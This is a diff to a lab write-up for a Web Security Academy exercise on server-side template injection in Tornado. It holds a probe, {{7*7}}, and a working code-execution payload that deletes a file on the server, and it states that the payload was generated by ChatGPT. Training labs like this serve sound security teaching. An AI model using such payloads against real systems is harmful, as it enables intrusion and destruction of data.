@@ -28,12 +28,13 @@
 
     1. Log in as `wiener:peter`.
     2. Use *"preferred name"* functionality.
-    3. Notice whatever is set it's reflected at; `https://uuid.web-security-academy.net/post?postId=<postnumber>`.
-    4. Change `POST` request to test for SSTI [Tornado](https://book.hacktricks.xyz/pentesting-web/ssti-server-side-template-injection#tornado-python) syntax.
+    3. Make a comment.
+    4. Notice *"preferred name"* is reflected at; `https://uuid.web-security-academy.net/post?postId=<postnumber>`.
+    5. Change `POST` request to test for SSTI [Tornado](https://book.hacktricks.xyz/pentesting-web/ssti-server-side-template-injection#tornado-python) syntax.
         ```
         blog-post-author-display: {{7*7}}
         ```
-    5. RCE to delete `morale.txt`.
+    6. RCE to delete `morale.txt`. (Payload is ChatGPT generated from Bug Hunter plugin.)
         ```
         {{__import__('os').popen('rm morale.txt').read()}}
         ```
